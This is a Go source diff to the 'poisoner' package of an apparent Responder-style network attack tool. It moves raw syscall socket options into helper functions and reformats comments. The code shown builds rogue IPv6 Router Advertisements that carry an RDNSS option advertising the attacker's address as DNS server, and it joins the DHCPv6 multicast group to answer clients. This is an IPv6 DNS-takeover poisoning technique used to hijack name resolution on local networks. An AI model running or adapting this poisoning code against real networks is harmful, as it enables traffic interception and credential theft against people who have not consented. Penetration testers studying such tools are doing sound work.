@@ -8,7 +8,6 @@ package poisoner
 import (
 	"encoding/binary"
 	"net"
-	"syscall"
 	"time"
 
 	"go-responder/internal/core"
@@ -58,7 +57,7 @@ func sendRouterAdvertisements(iface *net.Interface, ip6 net.IP) {
 	// Bind outgoing multicast to our interface so the RA goes out the right link.
 	if rc, err := pc.(*net.IPConn).SyscallConn(); err == nil {
 		rc.Control(func(fd uintptr) {
-			syscall.SetsockoptInt(int(fd), syscall.IPPROTO_IPV6, syscall.IPV6_MULTICAST_IF, iface.Index)
+			setMulticastIF6(fd, iface.Index)
 		})
 	}
 
@@ -81,20 +80,20 @@ func buildRA(ip6 net.IP) []byte {
 		ip16 = make([]byte, 16)
 	}
 	var b []byte
-	b = append(b, 134)    // ICMPv6 Type: Router Advertisement
-	b = append(b, 0)      // Code: 0
-	b = append(b, 0, 0)   // Checksum: kernel fills for SOCK_RAW IPPROTO_ICMPV6
-	b = append(b, 64)     // Cur Hop Limit
-	b = append(b, 0xC0)   // Flags: M=1 (Managed) | O=1 (Other config)
+	b = append(b, 134)                         // ICMPv6 Type: Router Advertisement
+	b = append(b, 0)                           // Code: 0
+	b = append(b, 0, 0)                        // Checksum: kernel fills for SOCK_RAW IPPROTO_ICMPV6
+	b = append(b, 64)                          // Cur Hop Limit
+	b = append(b, 0xC0)                        // Flags: M=1 (Managed) | O=1 (Other config)
 	b = binary.BigEndian.AppendUint16(b, 1800) // Router Lifetime (s)
 	b = binary.BigEndian.AppendUint32(b, 0)    // Reachable Time
 	b = binary.BigEndian.AppendUint32(b, 0)    // Retrans Timer
 
 	// RDNSS option (RFC 8106 §5.1)
 	// Type=25, Length in 8-byte units: (8 header + 16 addr) / 8 = 3
-	b = append(b, 25)    // Option Type: RDNSS
-	b = append(b, 3)     // Length: 3 * 8 = 24 bytes
-	b = append(b, 0, 0)  // Reserved
+	b = append(b, 25)                         // Option Type: RDNSS
+	b = append(b, 3)                          // Length: 3 * 8 = 24 bytes
+	b = append(b, 0, 0)                       // Reserved
 	b = binary.BigEndian.AppendUint32(b, 600) // Lifetime (s)
 	b = append(b, ip16...)
 
@@ -117,9 +116,9 @@ func serveDHCPv6(iface *net.Interface, ip6 net.IP) {
 	if uc, ok := pc.(*net.UDPConn); ok {
 		if rc, err := uc.SyscallConn(); err == nil {
 			rc.Control(func(fd uintptr) {
-				mreq := &syscall.IPv6Mreq{Interface: uint32(iface.Index)}
-				copy(mreq.Multiaddr[:], net.ParseIP("ff02::1:2").To16())
-				syscall.SetsockoptIPv6Mreq(int(fd), syscall.IPPROTO_IPV6, syscall.IPV6_JOIN_GROUP, mreq)
+				var group [16]byte
+				copy(group[:], net.ParseIP("ff02::1:2").To16())
+				joinMulticast6(fd, iface.Index, group)
 			})
 		}
 	}
